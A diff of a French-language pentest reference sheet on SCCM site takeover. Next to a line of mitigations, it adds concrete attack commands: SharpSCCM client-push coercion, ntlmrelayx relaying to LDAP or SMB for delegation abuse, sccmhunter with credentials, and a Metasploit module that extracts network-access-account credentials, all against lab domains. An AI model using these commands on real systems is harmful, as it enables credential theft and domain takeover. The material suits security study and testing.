@@ -36,7 +36,8 @@ sections:
       - "**Parade** : correctif KB15599094, désactiver NTLM pour le client push, signature SMB, MAQ à 0."
   - titre: Outils
     points:
-      - "`SharpSCCM invoke client-push -th hôte-attaquant`"
-      - "`ntlmrelayx.py --no-smb-server -socks` puis client MSSQL via SOCKS"
-      - "`sccmhunter` pour la reconnaissance et l'attaque SCCM"
-      - "Référence : SpecterOps, « SCCM Site Takeover » (Chris Thompson, 2023)"
+
+      - "`SharpSCCM.exe invoke client-push -t cible.domaine.lab` depuis un client compromis — le serveur de site s'authentique vers l'attaquant avec son compte machine (`-a` compte alternatif, `-c` certificat, `-i` client-id)."
+      - "Côté réception : `ntlmrelayx.py -t ldap://dc01.domaine.lab --delegate-access --no-dump` (RBCD sur le serveur de site) ou `-t smb://sitesrv01.domaine.lab -smb2support` quand la signature n'est pas exigée ; `-socks` pour garder la session."
+      - "Sans SharpSCCM : `sccmhunter.py http -u administrateur -p motdepasse -d domaine.lab -dc-ip 10.0.0.10 -auto` ; Metasploit `auxiliary/admin/sccm/get_naa_credentials`."
+      - "Référence : SpecterOps, « SCCM Site Takeover » (Chris Thompson, 2023)."
